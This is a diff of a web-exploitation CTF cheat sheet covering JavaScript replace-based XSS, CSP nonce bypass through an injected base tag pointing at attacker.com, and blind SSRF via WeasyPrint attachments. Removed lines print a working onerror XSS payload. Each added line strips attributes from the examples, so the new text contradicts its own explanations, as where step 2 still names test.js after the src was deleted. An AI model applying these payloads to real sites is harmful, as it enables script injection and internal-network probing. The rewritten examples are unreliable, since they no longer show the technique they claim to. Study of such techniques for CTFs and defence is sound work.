@@ -1769,7 +1769,7 @@ Exploit: POST directly to `/api/autosave` with XSS payload.
 ## JavaScript String Replace Exploitation
 
 `.replace()` special patterns: `$\`` = content BEFORE match, `$'` = content AFTER match
-Payload: `<img src="abc$\`<img src=x onerror=alert(1)>">`
+Payload: `<img>`
 
 ---
 
@@ -2431,7 +2431,7 @@ Notice: no `base-uri` directive.
 
 **How it works:**
 1. The `<base href="https://attacker.com/">` tag changes the base URL for all relative URLs on the page
-2. When the browser encounters `<script nonce="abc123" src="test.js">`, it resolves `test.js` relative to the new base -> `https://attacker.com/test.js`
+2. When the browser encounters `<script nonce="abc123">`, it resolves `test.js` relative to the new base -> `https://attacker.com/test.js`
 3. The script has a valid nonce, so CSP allows it
 4. The script loads from the attacker's server, executing arbitrary JavaScript
 
@@ -2455,7 +2455,7 @@ fetch('/api/flag')
 
 **Defense:** Always include `base-uri 'self'` or `base-uri 'none'` in CSP policies that use nonces. This prevents `<base>` tag injection from redirecting script sources.
 
-**Detection:** Check CSP for `script-src 'nonce-...'` combined with missing `base-uri` directive. Look for nonced `<script src="relative.js">` tags (relative URL, not absolute) that appear after a potential injection point.
+**Detection:** Check CSP for `script-src 'nonce-...'` combined with missing `base-uri` directive. Look for nonced `<script>` tags (relative URL, not absolute) that appear after a potential injection point.
 
 **References:** BSidesSF 2026 "web-tutorial-2"
 
@@ -3749,7 +3749,7 @@ Chrome's IDNA/punycode normalization converts fullwidth Unicode characters (U+FF
 
 ## CSP Nonce Bypass via base Tag Hijacking (BSidesSF 2026)
 
-**Pattern:** CSP uses `script-src 'nonce-xxx'` but missing `base-uri` directive. Inject `<base href="https://attacker.com/">` before a nonced `<script src="relative.js">` -- script loads from attacker server but satisfies CSP via the valid nonce. Defense: always include `base-uri 'self'`. See client-side-advanced.md（上游路径：`client-side-advanced.md#csp-nonce-bypass-via-base-tag-hijacking-bsidessf-2026`）.
+**Pattern:** CSP uses `script-src 'nonce-xxx'` but missing `base-uri` directive. Inject `<base href="https://attacker.com/">` before a nonced `<script>` -- script loads from attacker server but satisfies CSP via the valid nonce. Defense: always include `base-uri 'self'`. See client-side-advanced.md（上游路径：`client-side-advanced.md#csp-nonce-bypass-via-base-tag-hijacking-bsidessf-2026`）.
 
 ## JA4/JA4H TLS Fingerprint Matching (BSidesSF 2026)
 
@@ -6027,7 +6027,7 @@ See also: server-side-advanced.md（上游路径：`server-side-advanced.md`） 
 **Pattern (Web 2 Doc 1/2):** App converts user-supplied URL to PDF using WeasyPrint. Attachment fetches bypass internal header checks and can read local files.
 
 ## Variant 1: Blind SSRF via Attachment Oracle
-WeasyPrint `<a rel="attachment" href="...">` fetches the URL in a separate codepath without `X-Fetcher` or similar internal headers. If the target is localhost-only, the attachment fetch succeeds from localhost.
+WeasyPrint `<a rel="attachment">` fetches the URL in a separate codepath without `X-Fetcher` or similar internal headers. If the target is localhost-only, the attachment fetch succeeds from localhost.
 
 **Boolean oracle:** Embedded file appears in PDF only when target returns HTTP 200:
 ```python
